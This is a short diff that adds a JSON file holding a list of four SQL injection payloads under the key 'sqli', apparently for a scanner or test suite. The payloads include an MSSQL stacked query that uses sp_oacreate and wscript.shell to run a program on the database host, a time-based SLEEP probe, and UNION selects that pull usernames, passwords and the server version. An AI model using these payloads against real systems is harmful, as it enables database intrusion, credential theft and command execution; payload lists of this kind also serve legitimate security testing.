@@ -1,0 +1,8 @@
+{
+  "sqli": [
+    "; declare @o int exec sp_oacreate 'wscript.shell', @o out exec sp_oamethod @o, 'run', NULL, 'notepad.exe' --",
+    "AND SLEEP(5)",
+    "UNION SELECT username, password FROM users",
+    "1' UNION SELECT @@version, 2, 3 --"
+  ]
+}
